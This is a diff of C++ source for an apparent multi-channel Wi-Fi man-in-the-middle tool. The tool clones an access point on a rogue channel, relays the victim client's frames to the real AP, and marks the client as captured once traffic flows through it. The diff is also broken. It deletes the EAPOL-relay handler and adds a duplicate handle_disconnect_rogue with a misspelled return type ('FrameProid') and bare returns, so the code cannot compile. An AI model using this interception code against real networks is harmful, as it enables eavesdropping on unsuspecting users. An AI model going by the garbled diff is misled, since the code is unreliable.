@@ -92,30 +92,26 @@ void McMitm::handle_disconnect_rogue(const Dot11 &dot11) {
 		client_state.update_state(ClientState::Sent_to_rogue);
 	}
 }
-FrameProcess McMitm::handle_eapol_rogue(const MacAddr addr1, const MacAddr addr2, PDU &pdu, const frame_raw_t &raw) {
-	// EAPOL STA -> AP
-	if(addr1 == MacAddr(ap.get(SK::mac)) && addr2 == client_state.get_mac() && is_eapol(pdu)) {
-		const auto eapol_msg = get_eapol_msg_num(raw);
-		if(eapol_msg == EapolMsg::Msg2 || eapol_msg == EapolMsg::Msg4) {
-			log(LogLevel::INFO, "Rogue channel: EAPOL {}/4 from STA -> AP real channel", static_cast<int>(eapol_msg));
-			send_to_real(pdu);
-		}
-		if(eapol_msg == EapolMsg::Msg4 && client_state.get_state() >= ClientState::Sent_to_rogue) {
-			client_state.update_state(ClientState::GotMitm);
-			if(hooks) hooks->on_client_connected(*this);
-			if(only_to_mitm) stop_mitm = true;
-		}
-		return STOP;
+FrameProid McMitm::handle_disconnect_rogue(const Dot11 &dot11) {
+	if(!dot11.find_pdu<Dot11Deauthentication>() && !dot11.find_pdu<Dot11Disassoc>()) { return; }
+	if(const auto *deauth = dot11.find_pdu<Dot11Deauthentication>()) {
+		log(LogLevel::INFO, "Rogue channel: client Deauth reason={}", deauth->reason_code());
 	}
-	return CONTINUE;
+	if(client_state.get_state() < ClientState::GotMitm) {
+		client_state.update_state(ClientState::Target_disconnected);
+	} else if(dot11.find_pdu<Dot11Disassoc>()) {
+		client_state.update_state(ClientState::Authenticated);
+	} else {
+		client_state.update_state(ClientState::Sent_to_rogue);
+	}
 }
 void McMitm::power_mgmt_response_rogue(MacAddr addr2, const Dot11 &dot11) const {
-	if(from_tins(dot11.addr1()) != MacAddr(rogue_ap.get(SK::mac))) return;
-	if(client_state.get_mac() != addr2) return;
-	const bool is_null = dot11.type() == Dot11::DATA
-		&& (dot11.subtype() == Dot11::DATA_NULL || dot11.subtype() == Dot11::QOS_DATA_NULL);
+	if(from_tins(dot11.addr1()) != MacAddr(rogue_ap.get(SK::mac))) { return; }
+	if(client_state.get_mac() != addr2) { return; }
+	const bool is_null =
+		dot11.type() == Dot11::DATA && (dot11.subtype() == Dot11::DATA_NULL || dot11.subtype() == Dot11::QOS_DATA_NULL);
 	const bool is_ps_poll = dot11.type() == Dot11::CONTROL && dot11.subtype() == Dot11::DOT11_PS_POLL;
-	if(!dot11.power_mgmt() || !(is_null || is_ps_poll)) return;
+	if(!dot11.power_mgmt() || !(is_null || is_ps_poll)) { return; }
 	log(LogLevel::WARNING, "Rogue channel: client {} going to sleep - waking with Null Data", addr2);
 	Dot11Data null_frame(tins_mac(addr2), tins_mac(rogue_ap.get(SK::mac)));
 	null_frame.addr3(tins_mac(rogue_ap.get(SK::mac)));
@@ -127,11 +123,10 @@ void McMitm::power_mgmt_response_rogue(MacAddr addr2, const Dot11 &dot11) const 
 }
 void McMitm::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
 	auto *dot11 = pdu->find_pdu<Dot11>();
-	if(!dot11) return;
+	if(!dot11) { return; }
 	//filter out different channels
 	if(const auto *rt = pdu->find_pdu<RadioTap>()) {
-		if(rt->present() & RadioTap::CHANNEL &&
-			rt->channel_freq() != dot11::channel_to_freq(netconfig.rogue_channel)) {
+		if(rt->present() & RadioTap::CHANNEL && rt->channel_freq() != dot11::channel_to_freq(netconfig.rogue_channel)) {
 			return;
 		}
 	}
@@ -140,7 +135,7 @@ void McMitm::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_raw_t 
 		log(LogLevel::DEBUG, "Rogue_cannel: Unknown frame type");
 		return;
 	}
-	if(dot11->find_pdu<Dot11Beacon>()) return;
+	if(dot11->find_pdu<Dot11Beacon>()) { return; }
 	power_mgmt_response_rogue(addr2, *dot11);
 #define SOLVE_OR_CONTINUE(handle_fun)                                                                                  \
 	if(handle_fun) return;
@@ -153,15 +148,15 @@ void McMitm::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_raw_t 
 		if(client_state.get_mac() == dot11->addr1() || client_state.get_state() > ClientState::Target_disconnected) {
 			display_traffic(*pdu, "Rogue channel");
 		}
-	} else if(from_tins(dot11->addr1()) == MacAddr(ap.get(SK::mac))){ // -> AP
+	} else if(from_tins(dot11->addr1()) == MacAddr(ap.get(SK::mac))) { // -> AP
 		if(client_state.get_mac() == addr2) {
 			handle_disconnect_rogue(*dot11);
 			send_to_real(raw);
 			display_traffic(*pdu, "Rogue channel", " -- MitM'ing");
 			if(dot11->type() == Dot11::DATA && client_state.get_state() < ClientState::GotMitm) {
 				client_state.update_state(ClientState::GotMitm);
-				if(hooks) hooks->on_client_connected(*this);
-				if(only_to_mitm) stop_mitm = true;
+				if(hooks) { hooks->on_client_connected(*this); }
+				if(only_to_mitm) { stop_mitm = true; }
 			}
 		}
 	} else if(client_state.get_mac() == from_tins(dot11->addr1()) || client_state.get_mac() == addr2) {
